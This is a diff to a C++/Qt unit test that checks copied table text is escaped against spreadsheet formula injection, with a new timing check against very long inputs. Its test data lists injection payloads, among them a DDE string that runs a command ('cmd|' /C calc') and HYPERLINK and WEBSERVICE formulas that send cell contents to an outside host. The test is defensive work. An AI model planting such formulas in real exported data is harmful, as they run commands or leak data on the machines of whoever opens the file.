@@ -276,12 +276,19 @@ void TestCopying::aTableDoesNothingInASpreadsheet()
     const QString asText = QStringLiteral("mso-number-format:'\\@'");
     for (const char *const text : {"=HYPERLINK(\"http://x/?\"&A1)", "+cmd|' /C calc'!A0", "-2+cmd|' /C calc'!A0", "@SUM(A1:A9)",
                                    " =WEBSERVICE(\"http://x\")", "='http://x/[a.xls]S'!A1", "+HYPERLINK (A1)", "=S1!$A$1",
-                                   "-1+WEBSERVICE (\"http://x\")", "='file:///x.ods'#$S.A1", "=F2(1)"}) {
+                                   "-1+WEBSERVICE (\"http://x\")", "='file:///x.ods'#$S.A1", "=F2(1)",
+                                   "=WEBSERVICE (A:A)", "=RUN ()", "+SUM ($1:$1)", "@SUM ($A:$B)"}) {
         const TableText table = one(QLatin1String(text));
         QVERIFY2(table.csv().startsWith(u'\'') || table.csv().startsWith(QLatin1String("\"'")), text);
         QVERIFY2(table.html(false).contains(asText) && table.html(true).contains(asText), text);
     }
-    QVERIFY(one(u'=' + QStringLiteral("a (").repeated(50'000)).csv().size() > 0); // (Soon.)
+    // However long, in a time that goes with the length.
+    for (const char *const part : {"a (", "a ", "|", "' ", "a!", "1", "(", "a1:"}) {
+        QElapsedTimer timer;
+        timer.start();
+        QVERIFY(!one(u'-' + QLatin1String(part).toString().repeated(300'000) + u'x').csv().isEmpty());
+        QVERIFY2(timer.elapsed() < 5000, part);
+    }
     // Words that look like one are only kept from being read as one.
     for (const char *const text : {"--verbose", "=1+1", "@media", "-", "+x", "+1 (555) 123-4567", "--verbose (optional)", "-a|--all",
                                    "@anna (lead)", "-5 (est.)", "-Wow!", "@media !important"}) {
